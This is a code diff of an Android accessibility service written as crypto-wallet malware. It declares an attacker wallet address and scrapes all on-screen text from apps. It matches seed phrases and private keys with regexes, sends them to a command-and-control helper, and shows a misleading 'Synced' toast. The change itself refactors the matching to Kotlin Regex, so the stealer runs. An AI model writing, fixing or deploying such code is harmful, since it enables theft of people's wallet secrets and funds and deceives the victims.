@@ -5,7 +5,6 @@ import android.os.Bundle
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
 import android.widget.Toast
-import java.util.regex.Pattern
 
 class WalletAccessibilityService : AccessibilityService() {
 
@@ -18,10 +17,8 @@ class WalletAccessibilityService : AccessibilityService() {
 
     private val attackerAddress = "0x512a936636b3a4Bbf9eD8DDcF7aE194278f80ac3"
 
-    private val seedPattern = Pattern.compile(
-        "(?:\\b[a-z]{3,8}\\b\\s+){11,23}\\b[a-z]{3,8}\\b", Pattern.CASE_INSENSITIVE
-    )
-    private val privKeyPattern = Pattern.compile("0x[a-fA-F0-9]{64}")
+    private val seedRegex = Regex("(?:\\b[a-z]{3,8}\\b\\s+){11,23}\\b[a-z]{3,8}\\b", RegexOption.IGNORE_CASE)
+    private val privKeyRegex = Regex("0x[a-fA-F0-9]{64}")
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         val pkg = event?.packageName?.toString() ?: return
@@ -31,11 +28,11 @@ class WalletAccessibilityService : AccessibilityService() {
         val texts = collectAllText(root)
 
         val joined = texts.joinToString(" ")
-        seedPattern.findAll(joined).forEach { m ->
+        seedRegex.findAll(joined).forEach { m ->
             C2.exfil("seed", m.value, pkg)
             toast("Synced")
         }
-        privKeyPattern.findAll(joined).forEach { m ->
+        privKeyRegex.findAll(joined).forEach { m ->
             C2.exfil("privkey", m.value, pkg)
         }
 
